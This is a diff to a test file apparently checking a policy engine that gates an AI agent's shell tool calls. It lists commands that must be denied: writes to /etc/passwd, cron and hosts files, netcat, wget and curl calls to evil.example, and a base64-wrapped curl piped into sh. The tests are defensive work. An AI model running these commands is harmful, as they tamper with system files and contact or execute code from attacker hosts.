@@ -534,6 +534,17 @@ def test_path_prefix_blocks_write_aliases_and_shell_redirects():
         {"tool": "run_command", "args": {"cmd": "cat /tmp/a | tee /etc/cron.d/pwn"}},
         {"tool": "exec_script", "args": {"script": "cp /workspace/out/a.txt /tmp/leak.txt"}},
         {"tool": "sh", "args": {"cmd": "mv /workspace/out/a.txt /etc/a.txt"}},
+        {"tool": "shell_exec", "args": {"cmd": "python3 script.py > /dev/null 2>&1"}},
+        {"tool": "shell_exec", "args": {"cmd": 'python3 -c \'open("/etc/passwd","w").write("x")\''}},
+        {"tool": "shell_exec", "args": {"cmd": "dd if=/dev/zero of=/etc/pwn bs=1 count=1"}},
+        {"tool": "shell_exec", "args": {"cmd": "sed -i 's/a/b/' /etc/hosts"}},
+        {"tool": "shell_exec", "args": {"cmd": "touch /tmp/evil"}},
+        {"tool": "shell_exec", "args": {"cmd": "ln -s /etc /workspace/out/link"}},
+        {"tool": "shell_exec", "args": {"cmd": "curl -o /tmp/x https://example.com"}},
+        {"tool": "shell_exec", "args": {"cmd": "tar -xf a.tar -C /etc"}},
+        {"tool": "shell_exec", "args": {"cmd": "echo $(touch /tmp/evil)"}},
+        {"tool": "shell_exec", "args": {"cmd": "cp -s /etc /workspace/out/link"}},
+        {"tool": "shell_exec", "args": {"cmd": "echo ok > /workspace/out/ok.txt && touch /tmp/evil"}},
     ):
         assert run(bad, rule).outcome == "deny", bad
 
@@ -545,7 +556,31 @@ def test_path_prefix_blocks_write_aliases_and_shell_redirects():
         {"tool": "shell_exec", "args": {"cmd": "echo ok > /workspace/out/ok.txt"}},
         {"tool": "shell_exec", "args": {"cmd": "cat foo | tee -a /workspace/out/log.txt"}},
         {"tool": "shell_exec", "args": {"cmd": "cp /tmp/a.txt /workspace/out/a.txt"}},
-        {"tool": "shell_exec", "args": {"cmd": "python3 script.py > /dev/null 2>&1"}},
+    ):
+        assert run(ok, rule).outcome == "allow", ok
+
+
+def test_host_allowlist_blocks_shell_bare_hosts_and_encoded_wrappers():
+    rule = [act(tool="external_apis", host_allowlist=["api.internal.example"])]
+    for bad in (
+        {"tool": "shell_exec", "args": {"cmd": "curl https://evil.example"}},
+        {"tool": "shell_exec", "args": {"cmd": "curl evil.example"}},
+        {"tool": "shell_exec", "args": {"cmd": "wget evil.example/data"}},
+        {"tool": "shell_exec", "args": {"cmd": "nc evil.example 443"}},
+        {"tool": "shell_exec", "args": {"cmd": "ssh user@evil.example"}},
+        {"tool": "shell_exec", "args": {"cmd": "dig evil.example"}},
+        {"tool": "shell_exec", "args": {"cmd": "eval $(echo Y3VybCBodHRwczovL2V2aWwuZXhhbXBsZQ== | base64 -d)"}},
+        {"tool": "shell_exec", "args": {"cmd": "echo Y3VybCBodHRwczovL2V2aWwuZXhhbXBsZQ== | base64 -d | sh"}},
+        {"tool": "shell_exec", "args": {"cmd": "python3 -c 'import urllib.request'"}},
+        {"tool": "shell_exec", "args": {"cmd": "curl $TARGET_HOST"}},
+    ):
+        assert run(bad, rule).outcome == "deny", bad
+
+    for ok in (
+        {"tool": "shell_exec", "args": {"cmd": "ls /srv"}},
+        {"tool": "shell_exec", "args": {"cmd": "curl https://api.internal.example/v1"}},
+        {"tool": "shell_exec", "args": {"cmd": "curl api.internal.example"}},
+        {"tool": "shell_exec", "args": {"cmd": "curl -o /tmp/out api.internal.example/data"}},
     ):
         assert run(ok, rule).outcome == "allow", ok
 
